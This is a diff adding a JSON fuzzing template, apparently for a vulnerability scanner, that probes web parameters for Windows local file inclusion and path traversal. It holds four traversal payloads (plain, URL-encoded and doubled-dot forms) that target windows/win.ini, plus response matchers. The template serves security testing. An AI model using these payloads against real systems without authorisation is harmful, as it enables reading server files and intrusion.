@@ -1,0 +1,15 @@
+{
+  "id": "lfi-windows",
+  "type": "fuzz",
+  "attack": "params",
+  "vuln_type": "lfi",
+  "info": {"name": "Local File Inclusion / Path Traversal (Windows)", "severity": "high",
+           "type": "lfi", "tags": ["lfi", "traversal", "windows", "fuzz"]},
+  "payloads": [
+    "../../../../../../../../windows/win.ini",
+    "..%5c..%5c..%5c..%5c..%5cwindows%5cwin.ini",
+    "C:\\windows\\win.ini", "....\\\\....\\\\windows\\\\win.ini"
+  ],
+  "matchers_condition": "or",
+  "matchers": [{"type": "word", "part": "body", "words": ["for 16-bit app support", "[fonts]", "[extensions]"], "condition": "or"}]
+}
